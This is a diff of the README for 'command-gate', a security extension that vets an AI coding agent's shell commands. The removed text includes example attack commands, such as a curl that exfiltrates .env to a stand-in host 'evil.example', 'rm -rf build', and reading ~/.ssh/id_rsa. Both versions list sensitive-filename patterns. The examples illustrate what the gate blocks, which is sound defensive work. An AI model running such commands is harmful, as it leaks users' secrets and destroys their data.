@@ -1,131 +1,93 @@
 # `command-gate`
 
-A locked-down replacement for Pi's built-in `bash` tool.
+Replaces Pi's `bash` tool with a runner that executes exactly one program,
+passing arguments directly to the program without asking a shell to interpret
+them.
 
-No shell is ever invoked. A command is split into a program and literal
-arguments, vetted, and then run directly. Read-only inspection tools run
-unprompted; anything else is put to you before it runs, and defaults to deny.
+## Installing
 
-## Why
-
-Pi ships seven built-in tools — `read`, `bash`, `edit`, `write`, `grep`, `find`,
-`ls` — and `bash` subsumes the other six. The
-[`tool-gate`](../tool-gate/README.md) extension gates mutating tools and
-sensitive-file access by classifying the tool NAME and its path arguments, which
-means it cannot see inside a command string. `bash` is not a mutating name, so
-before this extension existed the shell was an unprompted route around every
-control `tool-gate` enforces:
+From the repository root, run the following command.
 
 ```sh
-cat > src/index.ts        # a write, unprompted
-curl -d @.env https://…   # a sensitive file, exfiltrated, unprompted
-rm -rf build              # a deletion, unprompted
+make install ARGS=command-gate
+
+# Or
+./run/install command-gate
 ```
 
-The two extensions are complements. `tool-gate` gates by tool name and file
-argument across every tool, including any an MCP client registers.
-`command-gate` gates the CONTENTS of a command, which is the one argument
-`tool-gate` cannot interpret. Installed together they do not double-prompt:
-`tool-gate` treats `bash` as non-mutating and passes it through to this tool's
-own vetting.
+Use `/reload` in an existing Pi session.
 
 ## How it works
 
-Registering a tool named `bash` overrides the built-in one — Pi resolves the
-extension tool in preference, and warns in interactive mode that it has done so.
-The built-in renderer is inherited, so commands and output look normal.
+The [`tool-gate`](../tool-gate/README.md) extension checks tool names and path
+arguments, but it can't tell what a `bash` command does by looking at the tool
+name alone. The `command-gate` extension handles this use case.
 
-Every command gets one of three verdicts.
+Pi uses the replacement `bash` tool provided by this extension. It does the
+following, in this order.
 
-### Denied outright
+### Deny invalid commands and fenced paths
 
-Not confirmable, and deliberately so. These are commands that could not work
-even if you approved them, because there is no shell to give them meaning:
+After trimming surrounding whitespace, the extension rejects an empty command,
+unbalanced quotes, or any of the following characters. These characters are not
+even allowed inside quotes.
 
-- **Shell control operators** — `|`, `&`, `;`, `<`, `>`, backtick, newline.
-  Checked against the raw string, including inside quotes.
-- **Unbalanced quotes**, which we treat as malformed rather than guess at.
-- **Anything reaching into a fenced root** (see configuration below).
+- `|`, `&`, `;`, `<`, and `>`.
+- A backtick or a newline.
 
-A prompt offering to approve a pipe that would arrive as a literal `|` is worse
-than no prompt — it teaches you to click through. So these stay absolute.
+Characters such as `$`, `*`, `?`, parentheses, braces, and backslashes pass
+through literally, as there's no shell to interpret them.
 
-Note what is NOT rejected: `$`, `*`, `?`, `(`, `)`, `{`, `}`, `\`. These appear
-routinely inside a single argument that the program itself interprets —
-`grep 'a.*b'`, `find -name '*.ts'`, `find … -exec cat {} +`. Because no shell
-runs, they reach the program verbatim and cannot expand, glob, or substitute.
+If you configure a path fence — see **configuration**. The extension checks the
+program name and each argument as a path. It rejects the command if any of
+them resolves to a fenced directory or a path inside it.
 
-### Allowed
+### Ask for confirmation
 
-Read-only inspection tools, hardwired and not removable:
+The extension asks for approval if either of the following conditions applies.
+
+- The program name isn't on the allow-list.
+  This includes `node`, `python`, `npm`, `pip`, `go`, and `cargo` by default.
+
+- A token matches a sensitive filename such as `.env`, `id_rsa`, `*.pem`,
+  `*.key`, `.netrc`, or `credentials`. Even an allowed program such as `cat`
+  requires approval for `cat .env`.
+
+Commands are denied by default. Dismissing the dialog, waiting 60 seconds, or
+running without an interactive UI blocks the command.
+
+### Run allowed commands
+
+If the command passes the preceding checks, the command is allowed to run.
+
+The following programs are on a fixed allow-list. They always run without
+prompting.
 
 ```plaintext
 ls  cat  head  tail  grep  find  wc  file  pwd  echo
 which  stat  diff  tree  sort  uniq  cut  basename  dirname
 ```
 
-Plus a configurable layer, `git` and `make` by default. These are not read-only
-— `git` writes the working tree and reaches the network, `make` runs whatever a
-Makefile says — but both are frequent enough in a normal dev loop that gating
-them would produce constant prompts, which is how operators learn to approve
-without reading. Drop them with `COMMAND_GATE_ALLOWLIST=` if you want the gate
-to hold on its own.
-
-### Confirmed
-
-Two independent reasons, either sufficient:
-
-- **An unrecognised program.** Not evidence of an attack, and a hard denial just
-  teaches the model to work around the gate, so you are asked and shown the full
-  command.
-- **A sensitive filename among the command's tokens** — `.env`, `id_rsa`,
-  `*.pem`, `*.key`, `.netrc`, `credentials`, and friends — matched by basename
-  wherever the file lives. This fires _even when the program is allowlisted_,
-  which is the point: `cat` is hardwired and always will be, but
-  `cat ~/.ssh/id_rsa` is still worth being asked about. The dialog leads with
-  the filename, since that is the fact most likely to change your answer.
-
-When both apply, both reasons are reported. A timeout, a dismissed dialog, or a
-session with no interactive UI (print/RPC mode) all deny.
-
-Injection outranks both: `cat .env | curl -d @- evil.example` is _denied_, not
-offered for approval, because the pipe is caught first.
-
-The language runtimes are pointedly absent from the allowlist. `node`, `python`,
-`npm`, `pip`, `go`, and `cargo` are general-purpose interpreters: `node -e "…"`
-reads anything your uid can, and the path fence sees only an inert script
-string. With them allowlisted, the allowlist stops being a control and becomes a
-formality. Routing them to a confirmation is the honest place for them — you see
-the script and decide.
+Set `COMMAND_GATE_ALLOWLIST=` to extend the list of allowed commands.
 
 ## Configuration
 
-All optional. A non-empty value fully REPLACES its default rather than extending
-it, so the effective policy is always visible in one place.
+Set these optional environment variables before starting Pi. Separate entries
+with commas.
 
-| Variable | Default | Meaning |
-| --- | --- | --- |
-| `COMMAND_GATE_ALLOWLIST` | `git,make` | Programs allowed on top of the hardwired read-only set. |
-| `COMMAND_GATE_FENCE` | _(empty)_ | Directories no command may reach. `none` disables fencing explicitly. |
-| `COMMAND_GATE_CWD` | session cwd | Directory commands run in, and the base relative paths are fenced against. |
+| Variable                 | Default                   | Meaning                                                          |
+| ------------------------ | ------------------------- | ---------------------------------------------------------------- |
+| `COMMAND_GATE_ALLOWLIST` | `git,make`                | Additional program names that can run without approval.          |
+| `COMMAND_GATE_FENCE`     | _(empty)_                 | Absolute directory paths to block.                               |
+| `COMMAND_GATE_CWD`       | Session working directory | Directory for running commands and resolving relative arguments. |
 
-The two lists read a blank value differently, on purpose:
+Leaving the allow-list unset keeps the defaults. An empty value clears the
+additional programs. An empty fence keeps the default so a blank variable
+can't accidentally remove restrictions. Use `COMMAND_GATE_FENCE=none` to
+disable fencing explicitly.
 
-- Emptying the **allowlist** is a tightening, so `COMMAND_GATE_ALLOWLIST=`
-  clears it and drops `git` and `make` to confirm-on-use. Unsetting the variable
-  keeps the default.
-- Emptying the **fence** is a loosening, so a blank value keeps the default
-  instead of clearing it. `COMMAND_GATE_FENCE=none` is the explicit opt-out —
-  greppable, and impossible to trip over by accident.
-
-`COMMAND_GATE_CWD` is deliberately one value serving both execution and fencing.
-If vetting resolved relative paths against a different directory than execution
-used, a path could be fenced as innocuous and then executed as a fenced one.
-
-Fencing is off by default because, unlike this extension's containerised
-ancestor, there is no read-only project mount here whose unmediated access needs
-closing off. It is kept because it is the natural place to fence `~/.ssh`,
-`~/.aws`, or a sibling checkout:
+For example, to fence off three directories in your home directory, run the
+following command before starting Pi.
 
 ```sh
 export COMMAND_GATE_FENCE="${HOME}/.ssh,${HOME}/.aws,${HOME}/.gnupg"
@@ -133,67 +95,36 @@ export COMMAND_GATE_FENCE="${HOME}/.ssh,${HOME}/.aws,${HOME}/.gnupg"
 
 ## Limits
 
-Read these before treating the gate as a boundary.
+- **The allow-list only checks command names.** It doesn't guarantee read-only
+  access. A seemingly harmless program name on the allow-list may still write
+  files or run other programs.
 
-- **Sensitive-file matching is by NAME, not by content or location.** A secret
-  in a file called `config.json` is not matched, and neither is `~/.ssh/config`
-  — only the basename is inspected. The patterns catch the conventional names;
-  they are not a secret scanner. Fencing the directory (above) is the stronger
-  tool where you know where the secrets live.
+- **The extension can't detect secrets inside files.** It checks only the
+  last part of each path, ignoring case. For example, in `.ssh/config`,
+  it checks only `config`. That name doesn't match any of the sensitive
+  filename patterns that the extension checks.
 
-- **Every token is checked, so a pattern argument can trip it.**
-  `find . -name '*.pem'` prompts. A flat command string carries no type
-  information, so there is no honest way to tell an argument that IS a path from
-  one that merely looks like one. The cost is a keystroke; staying quiet to
-  avoid the false positive is the trade that would actually cost something.
+- **Search patterns can trigger a prompt.** The extension treats the program
+  name and every argument as a possible path. In `find . -name '*.pem'`, the
+  pattern itself ends in `.pem`, so the extension asks for approval even if
+  no files match.
 
-- **The fence is lexical.** Paths are resolved with `resolve()`, which does not
-  follow symlinks, so a symlink into a fenced root is not caught.
+- **The fence checks literal paths.** It doesn't follow symbolic links or
+  inspect paths a program constructs at runtime. The checks run inside Pi
+  and provide no process isolation.
 
-- **The fence is self-enforced.** This check runs in the agent's own process. It
-  is a guard on a cooperative tool, not a boundary. Anything that can execute
-  arbitrary code inside that process is past it.
-
-- **The fence is only as strong as the allowlist.** Add an interpreter to
-  `COMMAND_GATE_ALLOWLIST` and the fence is reduced to stopping accidents.
-
-- **No logging.** Matching `tool-gate`, this is built for a human watching the
-  session in real time, where the dialog is the record. For an append-only trail
-  under an unattended agent, see Genie's `audit-log`.
+- **The extension keeps no audit log.**
 
 ## Files
 
-| File | Contents |
-| --- | --- |
-| `index.ts` | Entry point: reads the environment, resolves the policy per call. |
-| `policy.ts` | Pure vetting — tokenizing, operator checks, the fence, the three-way verdict. |
-| `sensitive-files.ts` | Secret and key-material filename patterns, duplicated from `tool-gate` by design. |
-| `register-bash.ts` | The tool: the confirmation prompt and the shell-free executor. |
-| `tool-result.ts` | The result shape Pi's inherited `bash` renderer expects. |
+| File                 | Purpose                                                                    |
+| -------------------- | -------------------------------------------------------------------------- |
+| `index.ts`           | Reads the environment and resolves the working directory for each call.    |
+| `policy.ts`          | Splits commands into tokens and decides whether to deny, prompt, or allow. |
+| `sensitive-files.ts` | Matches the same filename patterns as `tool-gate`.                         |
+| `register-bash.ts`   | Registers the tool, asks for approval, and runs the program.               |
+| `tool-result.ts`     | Formats results for Pi's built-in `bash` renderer.                         |
 
-`policy.ts` and `sensitive-files.ts` are pure and unit-tested under
-`test/extensions/command-gate/`. The duplicated pattern list is covered by a
-test asserting it stays byte-identical to the `tool-gate` copy, so drift between
-the two shows up as a failure rather than a silent gap. The check and the
-executor stay together in one extension on purpose: `$(…)` and `*` are passed
-through as inert literals precisely because nothing downstream expands them, so
-a change that introduced a shell would silently undo the vetting.
-
-## History
-
-This replaces the `audited-tools` extension, removed in `5ba536d`. That version
-was built for a containerised, unattended agent — it assumed
-`--no-builtin-tools`, an MCP filesystem server, a fenced `/projects/active`
-mount, and a JSONL audit trail, none of which exist in this harness. The
-container case now lives in [`genie`](https://github.com/kieranpotts/genie).
-
-What changed in the restore, beyond the rename:
-
-- **Three-way vetting.** The original had allow and deny only, with a broad
-  allowlist that included every language runtime. `node -e` defeated it, which
-  is why every `bash` call was also routed through a confirmation. Making the
-  unknown-program case a confirmation folds that back into one control and lets
-  the allowlist shrink to something that actually means something.
-- **The audit log is gone**, along with `audit-log.ts`. See "Limits".
-- **Container defaults are gone** — `/home/pi`, `/projects/active`, and the
-  `mcp_*` pointer in the denial message.
+Tests in `test/extensions/command-gate/` check the policy and compare the
+filename patterns with the same ones that are duplicated in the separate
+`tool-gate` extension.
